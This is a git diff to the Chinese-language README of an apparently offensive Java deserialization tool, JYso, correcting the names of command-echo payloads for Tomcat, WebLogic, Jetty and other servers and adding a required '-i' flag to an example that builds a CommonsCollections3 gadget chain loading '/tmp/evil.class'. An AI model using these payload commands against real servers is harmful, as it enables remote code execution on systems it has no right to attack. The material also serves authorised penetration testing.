@@ -162,11 +162,11 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 - 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
 - 命令 `EX-SpringEcho`：Spring 命令执行回显
 - 命令 `EX-JbossEcho`：Jboss 命令执行回显
-- 命令 `EX-jettyEcho`：Jetty 命令执行回显
+- 命令 `EX-JettyEcho`：Jetty 命令执行回显
 - 命令 `EX-LinuxEcho1`：Linux 命令执行回显
 - 命令 `EX-LinuxEcho2`：Linux 命令执行回显
-- 命令 `EX-resinEcho`：Resin 命令执行回显
-- 命令 `EX-weblogicEcho`：Weblogic 命令执行回显
+- 命令 `EX-ResinEcho`：Resin 命令执行回显
+- 命令 `EX-WeblogicEcho`：Weblogic 命令执行回显
 - 命令 `EX-WindowsEcho`：Windows 命令执行回显
 - 命令 `EX-ResinEcho`：Resin 命令执行回显
 - 命令 `EX-WebsphereEcho`：websphere 命令执行回显
@@ -612,9 +612,10 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.ap
 示例：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
+java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class -i
 ```
 
+这里的尾部必须加上-i，不然会出现生成的类字节没有写入的情况
 
 
 # URLDNS 探测目标类
